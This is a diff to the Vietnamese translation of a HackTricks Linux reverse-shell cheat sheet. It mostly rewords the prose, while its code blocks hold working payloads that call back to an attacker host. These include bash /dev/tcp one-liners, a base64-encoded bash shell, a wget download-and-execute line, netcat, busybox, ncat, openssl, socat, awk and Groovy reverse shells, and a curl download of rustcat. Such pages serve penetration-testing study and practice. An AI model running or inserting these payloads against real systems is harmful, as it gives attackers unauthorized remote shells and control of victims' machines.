@@ -1,14 +1,14 @@
-# Shells - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>Shell - Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**Nếu có câu hỏi về bất kỳ shell nào trong số này, bạn có thể kiểm tra bằng** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
+Nếu bạn có thắc mắc về bất kỳ shell nào trong số này, bạn có thể kiểm tra bằng [explainshell](https://explainshell.com/).<sup>[[9]](#references)</sup>
 
-## Full TTY
+## <span class="translation-source-anchor" id="full-tty"></span>TTY đầy đủ
 
-**Sau khi có reverse shell**[ **hãy đọc trang này để có Full TTY**](full-ttys.md)**.**
+**Sau khi có được một reverse shell**[ **hãy đọc trang này để có TTY đầy đủ**](full-ttys.md).
 
-Các payload reverse shell cơ bản được liệt kê bên dưới cũng được ghi lại trong cheat sheet của HighOn.Coffee và PayloadsAllTheThings; hãy kiểm tra xem interpreter và tiện ích có sẵn trên mục tiêu hay không trước khi chọn payload.<sup>[[1]](#references)[[4]](#references)</sup>
+Các payload reverse shell cơ bản được tổng hợp bên dưới cũng được ghi chép trong các bảng tra cứu của HighOn.Coffee và PayloadsAllTheThings; hãy xác minh trình thông dịch và tiện ích có sẵn trên mục tiêu trước khi chọn một payload.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -25,9 +25,9 @@ exec 5<>/dev/tcp/<ATTACKER-IP>/<PORT>; while read line 0<&5; do $line 2>&5 >&5; 
 exec >&0
 ```
 
-Đừng quên kiểm tra với các shell khác: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh và bash.
+Đừng quên kiểm tra các shell khác: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh và bash.
 
-### Shell an toàn với ký hiệu
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>Shell an toàn với ký hiệu
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Giải thích về shell
+#### <span class="translation-source-anchor" id="shell-explanation"></span>Giải thích về shell
 
-Các điểm sau đây tóm tắt hành vi tương tác và chuyển hướng đã được tài liệu hóa của Bash:<sup>[[10]](#references)[[11]](#references)</sup>
+Các điểm sau tóm tắt hành vi tương tác và chuyển hướng được tài liệu hóa của Bash:<sup>[[10]](#references)[[11]](#references)</sup>
 
 1. **`bash -i`**: Phần này của lệnh khởi chạy một shell Bash tương tác (`-i`).
-2. **`>&`**: Phần này của lệnh là ký hiệu viết tắt để **chuyển hướng cả đầu ra tiêu chuẩn** (`stdout`) và **lỗi tiêu chuẩn** (`stderr`) đến **cùng một đích**.
+2. **`>&`**: Phần này của lệnh là cách viết tắt để **chuyển hướng cả đầu ra tiêu chuẩn** (`stdout`) và **lỗi tiêu chuẩn** (`stderr`) đến **cùng một đích**.
 3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Đây là một tệp đặc biệt **đại diện cho kết nối TCP đến địa chỉ IP và cổng được chỉ định**.
-   - Bằng cách **chuyển hướng các luồng đầu ra và lỗi đến tệp này**, lệnh sẽ gửi đầu ra của phiên shell tương tác đến máy của kẻ tấn công.
+   - Bằng cách **chuyển hướng luồng đầu ra và lỗi đến tệp này**, lệnh thực chất gửi đầu ra của phiên shell tương tác đến máy của kẻ tấn công.
 4. **`0>&1`**: Phần này của lệnh **chuyển hướng đầu vào tiêu chuẩn (`stdin`) đến cùng đích với đầu ra tiêu chuẩn (`stdout`)**.
 
-### Tạo trong tệp và thực thi
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>Tạo trong tệp rồi thực thi
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>Shell chuyển tiếp
 
-Khi có RCE nhưng reverse shell bị firewall, NAT hoặc bộ lọc outbound chặn, forward shell qua kênh RCE có thể cung cấp một phiên tương tác bán phần.<sup>[[12]](#references)</sup>
+Khi có thể khai thác RCE nhưng reverse shell bị chặn bởi tường lửa, NAT hoặc bộ lọc lưu lượng đi ra, forward shell thông qua kênh RCE có thể cung cấp một phiên tương tác bán phần.<sup>[[12]](#references)</sup>
 
-Một công cụ được khuyên dùng cho mục đích này là [toboggan](https://github.com/n3rada/toboggan.git), công cụ này bao bọc một primitive thực thi lệnh trong một phiên tương tác.<sup>[[12]](#references)</sup>
+Công cụ được đề xuất cho mục đích này là [toboggan](https://github.com/n3rada/toboggan.git), công cụ này đóng gói một cơ chế thực thi lệnh trong một phiên tương tác.<sup>[[12]](#references)</sup>
 
-Để sử dụng toboggan, hãy tạo một Python module phù hợp với ngữ cảnh RCE của hệ thống mục tiêu; interface của module yêu cầu một hàm `execute(command, timeout)` trả về đầu ra của lệnh.<sup>[[12]](#references)</sup> Ví dụ, một module có tên `nix.py` có thể được cấu trúc như sau:
+Để sử dụng toboggan, hãy tạo một mô-đun Python phù hợp với ngữ cảnh RCE của hệ thống mục tiêu; giao diện mô-đun yêu cầu một hàm `execute(command, timeout)` trả về đầu ra của lệnh.<sup>[[12]](#references)</sup> Ví dụ, mô-đun có tên `nix.py` có thể được cấu trúc như sau:
 
 ```python3
 import jwt
@@ -87,23 +87,23 @@ def execute(command: str, timeout: float = None) -> str:
     return response.text
 ```
 
-Chạy module bằng cú pháp dòng lệnh hiện tại của toboggan:<sup>[[12]](#references)</sup>
+Chạy mô-đun bằng cú pháp dòng lệnh hiện tại của toboggan:<sup>[[12]](#references)</sup>
 
 ```shell
 toboggan nix.py
 ```
 
-Điều này bắt đầu phiên tương tác. Với backend tích hợp sẵn của Burp Suite, dùng `toboggan --request burp_request.xml`; với backend command-wrapper, dùng `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
+Thao tác này khởi chạy phiên tương tác. Với backend Burp Suite tích hợp sẵn, hãy dùng `toboggan --request burp_request.xml`; với backend dạng trình bao lệnh, hãy dùng `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
 
-Một lựa chọn khác là implementation forward-shell của `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
+Một lựa chọn khác là phần triển khai forward shell của `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
 
 Bạn cần chỉnh sửa các phần sau:<sup>[[13]](#references)</sup>
 
-- URL của host dễ bị tấn công
-- Prefix và suffix của payload (nếu có)
-- Cách gửi payload (headers? data? thông tin bổ sung?)
+- URL của máy chủ dễ bị tấn công
+- Tiền tố và hậu tố của payload (nếu có)
+- Cách gửi payload (tiêu đề? dữ liệu? thông tin bổ sung?)
 
-Sau đó, bạn có thể **gửi lệnh** hoặc dùng **lệnh `upgrade`** để có một PTY đầy đủ; implementation kiểm tra output theo khoảng thời gian xấp xỉ 1,3 giây.<sup>[[13]](#references)</sup>
+Sau đó, bạn có thể **gửi lệnh** hoặc dùng **lệnh `upgrade`** để có được một PTY đầy đủ; phần triển khai thăm dò đầu ra theo khoảng thời gian xấp xỉ 1,3 giây.<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -125,7 +125,7 @@ busybox nc <ATTACKER-IP> <PORT> -e /bin/sh
 busybox nc <ATTACKER-IP> <PORT> -e sh
 ```
 
-Nếu có `busybox nc` nhưng việc thực thi tương tác không ổn định, hãy điều chỉnh mẫu FIFO từ phần `nc` cho applet này:<sup>[[2]](#references)[[8]](#references)</sup>
+Nếu có `busybox nc` nhưng việc thực thi tương tác không ổn định, hãy điều chỉnh mẫu FIFO trong phần `nc` cho applet đó:<sup>[[2]](#references)[[8]](#references)</sup>
 
 ```bash
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <PORT> >/tmp/f
@@ -156,7 +156,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | telnet <ATTACKER-I
 while true; do nc -l <port>; done
 ```
 
-Sử dụng cùng chuỗi đầu vào Enter/CTRL+D được mô tả trong phần Whois.<sup>[[3]](#references)</sup>
+Sử dụng cùng chuỗi thao tác nhập Enter/CTRL+D được mô tả trong phần Whois.<sup>[[3]](#references)</sup>
 
 **Nạn nhân**
 
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### Thông qua proxy outbound được chỉ định rõ
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>Thông qua proxy đi ra được chỉ định rõ ràng
 
-Nếu target có thể truy cập proxy HTTP `CONNECT` hoặc SOCKS nhưng không thể mở kết nối TCP trực tiếp đến listener, hãy dùng **Ncat** ở chế độ connect. Proxy phải cho phép tunnel đến host và port của listener; `CONNECT` chỉ chuyển tiếp byte sau khi thiết lập, vì vậy shell thuần **không** phải là lưu lượng HTTP và cũng không được mã hóa chỉ vì sử dụng proxy HTTP.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+Nếu mục tiêu có thể kết nối đến proxy HTTP `CONNECT` hoặc SOCKS nhưng không thể mở kết nối TCP trực tiếp đến trình lắng nghe, hãy dùng **Ncat** ở chế độ kết nối. Proxy phải cho phép tạo đường hầm đến máy chủ và cổng của trình lắng nghe; `CONNECT` chỉ chuyển tiếp byte sau khi thiết lập, vì vậy một shell thông thường **không phải** là lưu lượng HTTP và cũng không được mã hóa chỉ vì sử dụng proxy HTTP.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,7 +232,7 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-Đối với proxy đã xác thực, Ncat chấp nhận `--proxy-auth` hoặc `NCAT_PROXY_AUTH` (cách thứ hai tránh đưa thông tin xác thực vào các đối số lệnh).<sup>[[23]](#references)</sup> Theo mặc định, proxy phân giải tên máy chủ đích; chỉ dùng `--proxy-dns local` khi cần phân giải cục bộ.<sup>[[23]](#references)</sup> Nếu proxy yêu cầu TLS hoặc các giao thức ứng dụng ngoài `CONNECT`, hãy dùng phương thức truyền tải được mã hóa phù hợp thay vì cho rằng cổng 443 có thể ngụy trang một raw shell; xem [tunneling and port forwarding](../tunneling-and-port-forwarding.md) để biết phương thức truyền tải dựa trên WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
+Với proxy có xác thực, Ncat chấp nhận `--proxy-auth` hoặc `NCAT_PROXY_AUTH` (cách sau tránh đưa thông tin xác thực vào đối số lệnh).<sup>[[23]](#references)</sup> Theo mặc định, proxy phân giải tên máy chủ đích; chỉ dùng `--proxy-dns local` khi cần phân giải cục bộ.<sup>[[23]](#references)</sup> Nếu proxy bắt buộc dùng TLS hoặc các giao thức ứng dụng ngoài `CONNECT`, hãy dùng phương thức truyền tải được mã hóa phù hợp thay vì cho rằng cổng 443 có thể ngụy trang một shell thô; xem [tạo đường hầm và chuyển tiếp cổng](../tunneling-and-port-forwarding.md) để biết về phương thức truyền tải dựa trên WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
 
 ## Golang
 
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (TCP tích hợp sẵn)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh (TCP tích hợp sẵn)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -303,7 +303,7 @@ zsh -c 'zmodload zsh/net/tcp; ztcp <ATTACKER-IP> <PORT>; zsh -i <&$REPLY >&$REPL
 
 ## Rustcat (rcat)
 
-[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – listener hiện đại kiểu netcat được viết bằng Rust.<sup>[[5]](#references)</sup>
+[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – trình lắng nghe hiện đại kiểu netcat, được viết bằng Rust.<sup>[[5]](#references)</sup>
 
 ```bash
 # Attacker – interactive listener with history & tab-completion
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-Các tính năng được dự án ghi lại gồm:<sup>[[5]](#references)</sup>
+Các tính năng được dự án ghi lại bao gồm:<sup>[[5]](#references)</sup>
 - Lịch sử lệnh và tự động hoàn thành bằng phím Tab ở chế độ tương tác
-- `-s` để chọn shell executable mà `connect` sử dụng
+- `-s` để chọn tệp thực thi shell được `connect` sử dụng
 
 ## pwncat-cs
 
-Nếu bạn đã có **bất kỳ raw reverse shell nào** nhưng muốn một listener có thể thiết lập phiên dễ sử dụng hơn, `pwncat-cs` có thể xử lý kết nối và thử tạo PTY từ xa.<sup>[[7]](#references)</sup>
+Nếu bạn đã có **bất kỳ reverse shell thô nào** nhưng muốn một trình lắng nghe có thể thiết lập phiên làm việc hữu dụng hơn, `pwncat-cs` có thể xử lý kết nối và thử tạo PTY từ xa.<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-Nó cũng hỗ trợ các kênh `ssl-bind` và `ssl-connect` **được mã hóa**, nên bạn có thể kết hợp với payload `ncat --ssl` hoặc `socat OPENSSL:` khi cần mã hóa lưu lượng truyền tải.<sup>[[7]](#references)</sup>
+Nó cũng hỗ trợ các kênh **được mã hóa** `ssl-bind` và `ssl-connect`, vì vậy bạn có thể kết hợp nó với payload `ncat --ssl` hoặc `socat OPENSSL:` khi cần mã hóa phương thức truyền tải.<sup>[[7]](#references)</sup>
 
-## revsh (được mã hóa và sẵn sàng pivot)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh (được mã hóa và sẵn sàng pivot)
 
-`revsh` là một client/server C nhỏ gọn, cung cấp TTY đầy đủ qua **đường hầm Diffie-Hellman được mã hóa** và có thể tùy chọn gắn giao diện **TUN/TAP** để pivoting ngược kiểu VPN.<sup>[[6]](#references)</sup>
+`revsh` là một ứng dụng khách/máy chủ C nhỏ gọn, cung cấp TTY đầy đủ qua **đường hầm Diffie-Hellman được mã hóa** và có thể tùy chọn kết nối giao diện **TUN/TAP** để pivot kiểu VPN ngược.<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -349,16 +349,16 @@ revsh -c 0.0.0.0:443
 ./revsh <ATTACKER-IP>:443
 ```
 
-Các flag hữu ích được tài liệu `revsh` ghi lại gồm:<sup>[[6]](#references)</sup>
-- `-b`: chế độ bind-shell (bật ở cả hai đầu)
+Các cờ hữu ích được `revsh` ghi lại bao gồm:<sup>[[6]](#references)</sup>
+- `-b`: chế độ bind shell (bật ở cả hai đầu)
 - `-D [LHOST:]LPORT` hoặc `-B [RHOST:]RPORT`: chuyển tiếp SOCKS 4/4a/5 động
-- `-x`: tắt tự động thiết lập proxy, bao gồm thiết lập TUN/TAP mặc định
+- `-x`: tắt cấu hình proxy tự động, bao gồm cả cấu hình TUN/TAP mặc định
 
-Tunnel được mã hóa giúp tránh để lộ lưu lượng shell dưới dạng plaintext, nhưng bản thân nó không vượt qua chính sách mạng.<sup>[[6]](#references)</sup>
+Đường hầm được mã hóa giúp tránh để lộ lưu lượng shell dưới dạng văn bản thuần, nhưng bản thân nó không vượt qua chính sách mạng.<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-Phần này sử dụng các lệnh `req`, `s_server` và `s_client` của OpenSSL để tạo certificate và truyền shell qua TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+Phần này sử dụng các lệnh `req`, `s_server` và `s_client` của OpenSSL để tạo chứng chỉ và mở shell qua TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
 Kẻ tấn công (Kali)
 
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-Bạn vẫn có thể sử dụng mẫu **two-listener** cổ điển khi muốn tách riêng các kênh đầu vào/đầu ra.<sup>[[16]](#references)[[17]](#references)</sup>
+Bạn vẫn có thể dùng mẫu **hai trình lắng nghe** kinh điển khi muốn tách riêng các kênh đầu vào/đầu ra.<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Shell liên kết
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Shell ngược
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -419,7 +419,7 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 while true; do nc -l 79; done
 ```
 
-Để gửi lệnh, hãy nhập lệnh, nhấn Enter rồi nhấn CTRL+D (để dừng STDIN).<sup>[[3]](#references)</sup>
+Để gửi lệnh, hãy viết lệnh ra, nhấn Enter rồi nhấn CTRL+D (để ngừng STDIN).<sup>[[3]](#references)</sup>
 
 **Nạn nhân**
 
@@ -456,13 +456,13 @@ BEGIN {
 
 ## Xterm
 
-Thao tác này sẽ thử kết nối đến hệ thống của bạn qua cổng 6001.<sup>[[2]](#references)</sup>
+Lệnh này sẽ thử kết nối đến hệ thống của bạn qua cổng 6001.<sup>[[2]](#references)</sup>
 
 ```bash
 xterm -display 10.0.0.1:1
 ```
 
-Để bắt reverse shell, hãy sử dụng X server đang lắng nghe trên cổng 6001 như minh họa bên dưới.<sup>[[2]](#references)</sup>
+Để nhận shell ngược, hãy dùng máy chủ X đang lắng nghe trên cổng 6001 như minh họa bên dưới.<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-bởi [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). LƯU Ý: Java reverse shell cũng hoạt động với Groovy.<sup>[[18]](#references)</sup>
+bởi [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). LƯU Ý: Shell ngược Java cũng hoạt động với Groovy.<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,13 +484,13 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Bảng tổng hợp Reverse Shell: PHP, ASP, Netcat, Bash & Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Bảng tổng hợp Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
-- [3] [Sử dụng Whois và Finger cho Reverse Shell](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings - Bảng tổng hợp Reverse Shell](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat - Trình lắng nghe port hiện đại và reverse shell](https://github.com/robiot/rustcat)
-- [6] [revsh - Reverse shell hỗ trợ terminal, tunneling dữ liệu và khả năng pivoting nâng cao](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) - nền tảng post-exploitation](https://github.com/calebstewart/pwncat)
+- [1] [Bảng tra cứu shell ngược: PHP, ASP, Netcat, Bash & Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Bảng tra cứu shell ngược](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [3] [Sử dụng Whois và Finger cho shell ngược](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
+- [4] [PayloadsAllTheThings - Bảng tra cứu shell ngược](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat - Trình lắng nghe cổng và shell ngược hiện đại](https://github.com/robiot/rustcat)
+- [6] [revsh - Shell ngược hỗ trợ terminal, đường hầm dữ liệu và các khả năng pivot nâng cao](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) - nền tảng hậu khai thác](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Sổ tay tham khảo Bash: Chuyển hướng](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
@@ -501,12 +501,12 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [Reverse Shell thuần Groovy/Java](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [Reverse shell thuần Groovy/Java](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Proxying với Ncat](https://nmap.org/ncat/guide/ncat-proxy.html)
-- [21] [Thực thi lệnh với Ncat](https://nmap.org/ncat/guide/ncat-exec.html)
+- [20] [Chuyển tiếp qua Ncat](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [21] [Thực thi lệnh bằng Ncat](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
 - [23] [Hướng dẫn tham khảo Ncat](https://nmap.org/book/ncat-man.html)
-- [24] [README của wstunnel](https://github.com/erebe/wstunnel/blob/main/README.md)
+- [24] [Tệp README của wstunnel](https://github.com/erebe/wstunnel/blob/main/README.md)
 
 {{#include ../../banners/hacktricks-training.md}}
